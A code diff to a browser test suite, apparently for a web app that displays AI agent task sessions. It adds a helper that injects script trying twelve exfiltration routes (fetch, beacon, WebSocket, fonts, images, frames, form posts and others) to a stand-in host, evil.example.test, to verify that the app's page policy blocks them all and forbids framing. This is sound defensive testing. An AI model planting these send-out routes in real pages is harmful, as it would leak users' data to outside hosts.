@@ -82,6 +82,37 @@ async function attach(page, file) {
   await sleep(1000)
 }
 
+// The loads and the posts by which a script can send data to another host.
+const WAYS = ['beacon', 'events', 'fetch', 'font', 'form', 'frame', 'img', 'media', 'object', 'script', 'socket', 'style']
+const arrived = () => [...new Set(lab.attacker.flatMap((url) => url.split('/out/')[1] ?? []))].sort()
+const sendOut = (page) => page.evaluate(() => {
+  const to = (way) => `https://evil.example.test:9443/out/${way}`
+  const add = (tag, props) => document.body.appendChild(Object.assign(document.createElement(tag), props))
+  for (const send of [
+    () => fetch(to('fetch'), { mode: 'no-cors' }).catch(() => {}),
+    () => navigator.sendBeacon(to('beacon'), 'x'),
+    () => new EventSource(to('events')),
+    () => new WebSocket(to('socket').replace('https', 'wss')),
+    () => new FontFace('x', `url(${to('font')})`).load().catch(() => {}),
+    () => add('img', { src: to('img') }),
+    () => add('script', { src: to('script') }),
+    () => add('link', { rel: 'stylesheet', href: to('style') }),
+    () => add('iframe', { src: to('frame') }),
+    () => add('object', { data: to('object') }),
+    () => add('video', { src: to('media') }),
+    // The last one, because a form that goes out takes the page with it.
+    () => add('form', { action: to('form'), method: 'post' }).submit(),
+  ]) try { send() } catch {}
+})
+// The address of a frame with `src` on `page`, when it has loaded.
+async function framed(page, src) {
+  const element = await page.evaluateHandle((src) => new Promise((ok) => {
+    const e = Object.assign(document.createElement('iframe'), { src, onload: () => ok(e) })
+    document.body.append(e)
+  }), src)
+  return (await element.contentFrame()).url()
+}
+
 const tests = {
   async 'a session has tool calls, a permission question, a diff and attachments'() {
     const page = await openTask(A)
@@ -141,12 +172,20 @@ const tests = {
     await sleep(1500)
     assert.notEqual(await page.title(), 'OWNED')
     assert.equal(page.frames().length, 1)
-    // A script that got into the page can send nothing out.
-    assert.equal(await page.evaluate(() => fetch('https://evil.example.test:9443/exfil', { mode: 'no-cors' }).then(() => 'sent', () => 'blocked')), 'blocked')
     assert.deepEqual(lab.attacker, [])
+    // The policy of the page refuses each load and each post of a script to another host.
+    const free = await ann.newPage()
+    await free.goto(at('direct', '/api/fs/read/plain.html'))
+    await sendOut(free)
+    await until(`a page with no policy sends each way, but sent ${arrived()}`, () => arrived().length === WAYS.length)
+    assert.deepEqual(arrived(), WAYS)
+    lab.attacker.length = 0
+    await sendOut(page)
+    await sleep(2000)
+    assert.deepEqual(arrived(), [])
   },
 
-  async 'a page of task A cannot call task B of the same user'() {
+  async 'a page of task A cannot call or frame task B of the same user'() {
     const page = await openTask(A)
     const other = await openTask(B)
     await other.close()
@@ -176,6 +215,10 @@ const tests = {
       return r
     }, at(B, ''))
     assert.ok(!bare.includes('open') && !bare.includes('cors') && !bare.includes('basic'), String(bare))
+    // In a frame, another site could steer the clicks of the user in task B.
+    const plain = at('direct', '/api/fs/read/plain.html')
+    assert.equal(await framed(free, plain), plain, 'a page with no policy must load in a frame, or this test sees nothing')
+    assert.equal(await framed(free, at(B)), 'chrome-error://chromewebdata/')
     assert.deepEqual(routedTo(B).filter((r) => r.path.includes('foreign')), [], 'a request of another page reached actor B')
   },
 
